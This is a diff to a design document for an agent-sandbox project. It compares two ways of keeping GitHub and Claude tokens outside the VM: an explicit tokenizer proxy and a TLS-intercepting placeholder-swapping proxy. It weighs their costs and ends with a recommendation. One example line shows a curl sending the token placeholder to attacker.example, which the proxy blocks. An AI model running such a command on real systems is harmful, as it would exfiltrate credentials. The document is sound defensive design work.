@@ -768,49 +768,155 @@ Same argument as fenice's one VM per project.
 Policies" that also inject secrets ([networking](https://modal.com/docs/guide/sandbox-networking)).
 The same trend again.
 
-### 4.3 Credentials outside the VM: what it would mean for fenice
+### 4.3 Credentials outside the VM: how it works, and what it would mean for fenice
 
 Today (decision 14, ADR 0007): the CLI gives the VM a fine-grained GitHub
 token over SSH, and the VM has its own Claude Code login. The Host never sees
 a token. THREAT_MODEL.md section 5 lists both as exposed when the VM is
 compromised, until revoked by hand.
 
-The sandbox design: a proxy outside the VM holds the token and adds it only
-to requests for `github.com` and `api.github.com` (and to
-`api.anthropic.com` for Claude). The VM holds a placeholder.
+The projects above keep the token outside the VM in one of two ways. I read
+the code of one project of each kind, at a pinned commit. For Docker `sbx`,
+Vercel and E2B the description comes from their documentation only; I did
+not look for their source code.
 
-What it gains:
+#### Design A: the client asks an explicit proxy (Fly tokenizer)
 
-- A hostile agent cannot copy the token out. The token dies with the VM, or
-  is revoked in one place.
-- The token can be limited by method and path, which a fine-grained token
-  cannot: for example, no `DELETE` and no `POST /user/keys`.
+Code read: [superfly/tokenizer at `6cafe1d`](https://github.com/superfly/tokenizer/tree/6cafe1d230d99b538832914357e9baba5a7cc323)
+(2026-11-30, Apache-2.0).
+
+1. Whoever creates the secret encrypts it to the proxy's public key, with a
+   NaCl sealed box. The sealed blob holds the token and its rules, for
+   example `allowed_hosts` ([`secret.go` line 68](https://github.com/superfly/tokenizer/blob/6cafe1d230d99b538832914357e9baba5a7cc323/secret.go#L68)).
+   The client gets only the blob and cannot decrypt it.
+2. The client sends **plain HTTP** to the proxy, with the blob in a
+   `Proxy-Tokenizer` header and its own password in `Proxy-Authorization`.
+   From the [README](https://github.com/superfly/tokenizer/blob/6cafe1d230d99b538832914357e9baba5a7cc323/README.md):
+
+   ```
+   conn.get("http://api.stripe.com")      # http, not https: the proxy must read the request
+   ```
+
+3. The proxy opens the blob (`box.OpenAnonymous`,
+   [`tokenizer.go` line 383](https://github.com/superfly/tokenizer/blob/6cafe1d230d99b538832914357e9baba5a7cc323/tokenizer.go#L383)),
+   checks the `Host` header against `allowed_hosts`
+   ([`request_validator.go`](https://github.com/superfly/tokenizer/blob/6cafe1d230d99b538832914357e9baba5a7cc323/request_validator.go)),
+   adds the real header, deletes the `Proxy-*` headers (line 311), and dials
+   the real host **always with TLS** (`tls.DialWithDialer`, line 580). What
+   the upstream receives:
+
+   ```
+   GET / HTTP/1.1
+   Host: api.stripe.com
+   Authorization: Bearer my-stripe-api-token
+   ```
+
+4. It refuses `CONNECT` (line 225). The comment says why: the check reads the
+   `Host` header, but a tunnel goes to whatever the `CONNECT` line names, so a
+   client could use a secret against another host.
+5. It refuses to dial private, loopback, link-local and unspecified addresses
+   (`dialFunc`, from line 515), so it cannot be used to reach the local
+   network.
+6. The README names the attack the host list stops: a compromised client
+   sends the blob to "a service that simply echoes back the request" and
+   learns the token.
+
+So the client can *use* the token, but only toward the allowed hosts, and it
+never sees it. No CA is needed in the client. The cost: each tool must send
+`http://` URLs through the proxy. `git push https://github.com/...` and `gh`
+do not do that without changes, so for fenice this design needs wrappers.
+
+#### Design B: a transparent proxy that intercepts TLS (microsandbox; also Docker sbx, Vercel, E2B by their docs)
+
+Code read: [superradcompany/microsandbox at `9b601cf`](https://github.com/superradcompany/microsandbox/tree/9b601cfc58f537ca962b14cd6a695330b437ef3c)
+(Apache-2.0).
+
+1. The host side makes a CA for the sandbox
+   ([`tls/ca.rs`](https://github.com/superradcompany/microsandbox/blob/9b601cfc58f537ca962b14cd6a695330b437ef3c/crates/network/lib/engine/tls/ca.rs)).
+   The guest agent installs it into the system bundle and sets
+   `SSL_CERT_FILE`, `REQUESTS_CA_BUNDLE` and `NODE_EXTRA_CA_CERTS`
+   ([`agentd/lib/tls.rs`](https://github.com/superradcompany/microsandbox/blob/9b601cfc58f537ca962b14cd6a695330b437ef3c/crates/agentd/lib/tls.rs)).
+2. The guest gets a placeholder, such as `$MSB_API_KEY`, in place of the
+   secret, and uses its normal tools with `https://` URLs.
+3. The proxy reads the TLS ClientHello, takes the SNI, ends the guest's TLS
+   with a certificate it makes for that name, and opens its own verified TLS
+   connection to the real server
+   ([`tls/proxy.rs`](https://github.com/superradcompany/microsandbox/blob/9b601cfc58f537ca962b14cd6a695330b437ef3c/crates/network/lib/engine/tls/proxy.rs),
+   lines 1 to 6). Upstream certificates are checked against the host's roots
+   by default ([docs/networking/tls.mdx](https://github.com/superradcompany/microsandbox/blob/9b601cfc58f537ca962b14cd6a695330b437ef3c/docs/networking/tls.mdx)).
+4. In the decrypted bytes it looks for each placeholder
+   ([`secrets/handler.rs`](https://github.com/superradcompany/microsandbox/blob/9b601cfc58f537ca962b14cd6a695330b437ef3c/crates/network/lib/engine/secrets/handler.rs)).
+   For a connection whose SNI matches the secret's `allowed_hosts`, it
+   replaces the placeholder with the value. It also decodes
+   `Authorization: Basic <base64>` and replaces inside it (lines 430 to 445),
+   which is the form `git` uses over HTTPS. It checks that the HTTP `Host` or
+   HTTP/2 `:authority` matches the SNI.
+5. For a connection to any other host, a placeholder in the traffic is a
+   violation: the request is blocked, and can be logged or end the sandbox
+   (`Block`, `BlockAndLog`, `BlockAndTerminate`). It keeps a short tail of the
+   previous write, so a placeholder split across two TCP writes is still
+   caught.
+6. A secret with `require_tls_identity` is only substituted on connections
+   the proxy intercepted itself. It defaults to true
+   ([`model/config/builder.rs` line 865](https://github.com/superradcompany/microsandbox/blob/9b601cfc58f537ca962b14cd6a695330b437ef3c/crates/network/lib/model/config/builder.rs#L865)).
+
+So existing tools work unchanged. The example for fenice:
+
+```
+fowl$ git push      # git sends: Authorization: Basic base64("x-access-token:$FENICE_GH")
+# proxy: SNI is github.com, allowed; decode Basic, swap $FENICE_GH for the real token,
+#        re-encode, send over its own TLS connection to github.com
+fowl$ curl -H "Authorization: token $FENICE_GH" https://attacker.example/
+# proxy: SNI is attacker.example, not allowed; placeholder seen; request blocked and logged
+```
+
+The cost is size and parsing. The handler is 3130 lines before its tests and
+the TLS relay 776, because it must understand HTTP/1 framing, chunked bodies,
+HTTP/2 frames and HPACK headers, and WebSocket upgrades, all written by a
+hostile guest. Issue
+[#1422](https://github.com/superradcompany/microsandbox/issues/1422) shows how
+it fails: interception was left off for a secret added later, and the
+placeholder went out unchanged, without an error.
+
+#### What fenice would gain
+
+- A hostile agent cannot copy the token out of the VM. The token dies with the
+  VM, or is revoked in one place.
+- The token is bound to hosts (both designs), and in a proxy that parses HTTP
+  it can also be bound to methods or paths, which a fine-grained token cannot
+  express. Vercel adds npm tokens only to `GET` and `HEAD` (section 4.2).
 - A stolen laptop disk holds no tokens inside the VM disks.
+- A memory snapshot of a suspended VM (#81) holds only placeholders.
 
-What it costs:
+#### What it would cost
 
-- **It reverses ADR 0007.** Something outside the VM holds the token. If it is
-  `feniced` or another process on the Host, the Host becomes a token store.
-  Note that the VM disks with their tokens already sit on the Host's data
-  partition today, so a Host compromise already exposes every token; the
-  extra exposure is smaller than it first looks.
-- **The Host parses hostile HTTP.** A TLS-intercepting proxy is new code that
-  reads data from a hostile VM. It must run jailed, one per VM, as its own
-  uid, never inside `feniced`.
-- **A CA inside the VM.** The guest must trust the proxy's CA. Tools with their
-  own CA bundle need `NODE_EXTRA_CA_CERTS` or similar (E2B docs above).
-- **git over SSH cannot be proxied this way.** Pushes must use HTTPS.
+- **It reverses ADR 0007.** Something outside the VM holds the token. If that
+  is on the Host, the Host becomes a token store. Note that the VM disks, with
+  their tokens, already sit on the Host's data partition, so a Host
+  compromise exposes every token today; the extra exposure is smaller than it
+  first looks.
+- **The Host parses hostile input.** Design B is a TLS server and an HTTP/1,
+  HTTP/2 and WebSocket parser facing a hostile VM. It would have to run
+  jailed, one per VM, as its own uid, never inside `feniced`. Design A parses
+  only HTTP/1 and refuses `CONNECT`, which is much smaller.
+- **A CA inside the VM** (Design B only). Tools with their own CA bundle need
+  extra variables; a tool that pins certificates breaks.
+- **git over SSH cannot be handled.** Pushes must use HTTPS.
 - **The agent can still misuse the token while the VM runs**, for example push
   bad code. The proxy only stops the token from leaving.
-- Unverified: how the Claude Code subscription login refreshes when only a
-  placeholder is inside. Docker says it works for `sbx`; fenice would need to
-  test it.
+- **Unverified for Claude Code.** Docker's docs say the subscription sign-in
+  works with placeholders in `sbx`. I did not read how the login refreshes;
+  fenice would need to test it.
 
-My recommendation: decide this before M05 starts, because it changes the
-token flow, `fenice token`, the expiry columns in `fenice list`, and M02's
-network design (the proxy needs a place in each VM's network namespace). If
-fenice keeps tokens in the VM for v1, THREAT_MODEL.md should name the
-proxy design as the known alternative and say why it was not taken.
+#### Recommendation
+
+Decide before M05, because the choice changes the token flow, `fenice token`,
+the expiry columns in `fenice list`, and M02's network design (the proxy
+needs a place in each VM's network namespace). Design A is small enough to
+reason about but needs wrappers around `git` and `gh`; Design B works with
+every tool but is a large parser facing the attacker. If fenice keeps tokens
+in the VM for v1, THREAT_MODEL.md should name both designs and say why they
+were not taken.
 
 ---
 
